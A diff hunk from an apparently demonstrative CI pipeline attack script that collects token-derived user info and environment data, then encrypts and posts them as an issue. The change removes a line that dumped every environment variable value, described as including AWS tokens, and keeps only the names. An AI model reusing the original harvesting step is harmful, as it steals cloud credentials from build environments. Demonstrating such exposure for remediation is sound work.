@@ -68,9 +68,11 @@ if [ -n "$TOKEN" ]; then
   FINDINGS="$FINDINGS user info:"$'\n'"$USER_INFO"$'\n\n'
 fi
 
-# -- 4. Get env and add it to the payload, should include stuff like aws token
+# -- 4. env var NAMES only — the remediation list (stop mapping secrets
+# via env:); no values captured: no AWS creds, no OIDC token values.
+# This demo steals no cloud credentials.
 
-ENV_ALL="$(printenv)"
+ENV_ALL="$(printenv | cut -d= -f1)"
 FINDINGS="$FINDINGS env-vars:"$'\n'"$ENV_ALL"$'\n'
 
 # -- 5. encrypt everything, then post it as one issue ---------------------------
